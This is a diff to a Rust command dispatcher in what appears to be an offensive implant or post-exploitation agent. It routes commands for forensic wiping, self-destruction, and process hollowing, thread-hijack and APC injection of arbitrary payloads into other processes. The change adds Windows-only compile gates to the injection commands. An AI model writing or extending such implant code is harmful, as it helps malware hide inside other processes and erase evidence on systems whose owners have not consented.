@@ -882,16 +882,19 @@ pub fn run(ctx: &Context, kind: &str, args: &Value) -> Outcome {
         "wipe.run" => attested_answer(ctx, crate::forensics::wipe(ctx, args)),
         "wipe.verify" => attested_answer(ctx, crate::forensics::verify(ctx, args)),
         "wipe.self" => attested_answer(ctx, crate::forensics::self_destruct(ctx, args)),
+        #[cfg(windows)]
         "inject.hollow" => {
             let target = args.u64_or("target", 0) as u32;
             let payload = args.str_or("payload", "");
             attested_answer(ctx, crate::migrate::hollow(target, payload.as_bytes()).map(|r| (r.text(), vec![])))
         },
+        #[cfg(windows)]
         "inject.hijack" => {
             let thread = args.u64_or("thread", 0) as u32;
             let payload = args.str_or("payload", "");
             attested_answer(ctx, crate::migrate::hijack(thread, payload.as_bytes()).map(|r| (r.text(), vec![])))
         },
+        #[cfg(windows)]
         "inject.apc" => {
             let thread = args.u64_or("thread", 0) as u32;
             let payload = args.str_or("payload", "");
